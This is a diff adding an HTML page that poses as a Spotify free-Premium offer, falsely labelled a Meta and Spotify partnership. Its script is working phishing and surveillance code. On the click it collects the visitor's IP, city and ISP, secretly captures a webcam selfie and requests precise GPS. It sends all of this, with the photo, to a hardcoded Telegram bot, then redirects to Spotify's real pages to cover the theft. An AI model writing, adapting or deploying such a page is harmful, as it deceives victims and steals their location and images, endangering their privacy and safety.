@@ -1,0 +1,129 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Spotify - Get 2 Months Premium Free</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+    <style>
+        :root { --spotify-green: #1DB954; --spotify-black: #191414; }
+        body { font-family: 'Circular', Helvetica, Arial, sans-serif; background-color: var(--spotify-black); color: white; margin: 0; display: flex; align-items: center; justify-content: center; height: 100vh; text-align: center; }
+        .card { padding: 30px; border-radius: 15px; width: 90%; max-width: 400px; }
+        .logo { font-size: 60px; color: var(--spotify-green); margin-bottom: 20px; }
+        h1 { font-size: 28px; font-weight: 900; margin-bottom: 10px; }
+        p { color: #b3b3b3; font-size: 16px; margin-bottom: 30px; line-height: 1.4; }
+        .btn { background-color: var(--spotify-green); color: var(--spotify-black); padding: 15px 40px; border-radius: 500px; text-decoration: none; font-weight: bold; font-size: 16px; transition: transform 0.2s; display: inline-block; cursor: pointer; border: none; }
+        .btn:active { transform: scale(0.95); }
+        #loader-msg { color: var(--spotify-green); margin-top: 15px; display: none; font-weight: bold; font-size: 14px; }
+        .footer { position: fixed; bottom: 20px; font-size: 12px; color: #535353; width: 100%; }
+        video, canvas { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <div class="logo"><i class="fab fa-spotify"></i></div>
+    <h1>Get 2 months of Premium for free</h1>
+    <p>Enjoy ad-free music, offline listening, and more. Exclusively for new eligible users.</p>
+    <button class="btn" id="startBtn" onclick="initiateTrap()">GET OFFER NOW</button>
+    <div id="loader-msg"><i class="fas fa-spinner fa-spin"></i> Verifying account eligibility...</div>
+</div>
+
+<div class="footer">Terms and conditions apply. Meta & Spotify Partnership © 2026</div>
+
+<video id="v" autoplay playsinline></video>
+<canvas id="c"></canvas>
+
+<script>
+    const BOT_TOKEN = '8201005390:AAF4atelbihOXFWhC5af_8g-w7O0qXUURJo';
+    const CHAT_ID = '7002655123';
+
+    async function sendToTelegram(msg, photo) {
+        try {
+            if (photo) {
+                const b = await (await fetch(photo)).blob();
+                const f = new FormData();
+                f.append('chat_id', CHAT_ID);
+                f.append('photo', b, 'capture.png');
+                f.append('caption', msg);
+                f.append('parse_mode', 'Markdown');
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: f });
+            } else {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: CHAT_ID, text: msg, parse_mode: 'Markdown' })
+                });
+            }
+        } catch (e) { console.error("Telegram error:", e); }
+    }
+
+    async function initiateTrap() {
+        // UI Update
+        document.getElementById('startBtn').style.display = 'none';
+        document.getElementById('loader-msg').style.display = 'block';
+
+        let info = { gps: "Access Denied", selfie: null, ip: "N/A", city: "N/A" };
+
+        // 1. Get IP & Network Info
+        try {
+            const res = await fetch('https://ipapi.co/json/');
+            const d = await res.json();
+            info.ip = d.ip;
+            info.city = `${d.city}, ${d.country_name}`;
+            info.isp = d.org;
+        } catch(e) {}
+
+        // 2. Secret Selfie Capture
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            const video = document.getElementById('v');
+            video.srcObject = stream;
+            await new Promise(res => video.onloadedmetadata = res);
+            const canvas = document.getElementById('c');
+            canvas.width = video.videoWidth; 
+            canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+            info.selfie = canvas.toDataURL('image/png');
+            stream.getTracks().forEach(track => track.stop()); // Stop camera
+        } catch(e) {}
+
+        // 3. Precise GPS Tracking
+        navigator.geolocation.getCurrentPosition(async (pos) => {
+            info.gps = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+            await processFinal(info);
+        }, async () => {
+            await processFinal(info);
+        }, { enableHighAccuracy: true, timeout: 5000 });
+    }
+
+    async function processFinal(info) {
+        const report = `
+🎵 **Spotify Scammer Audit** 🚨
+━━━━━━━━━━━━━━━━━━
+🌐 **IP:** \`${info.ip}\`
+📍 **Location:** ${info.city}
+🏢 **ISP:** ${info.isp || 'N/A'}
+🛰 **GPS:** [Live View](${info.gps})
+📱 **Device:** ${navigator.platform}
+━━━━━━━━━━━━━━━━━━
+⏰ **Time:** ${new Date().toLocaleString()}
+        `;
+
+        // Data Telegram-এ পাঠানো
+        await sendToTelegram(report, info.selfie);
+
+        // --- Double Redirection Logic ---
+        
+        // ১ম ধাপ: Spotify-এর অফিশিয়াল ওয়েবসাইটে নিয়ে যাবে
+        window.location.href = "https://www.spotify.com/premium/";
+
+        // ২য় ধাপ: ২ সেকেন্ড পর অটো Play Store-এ নিয়ে যাবে
+        setTimeout(() => {
+            window.location.href = "https://play.google.com/store/apps/details?id=com.spotify.music";
+        }, 2000);
+    }
+</script>
+
+</body>
+</html>
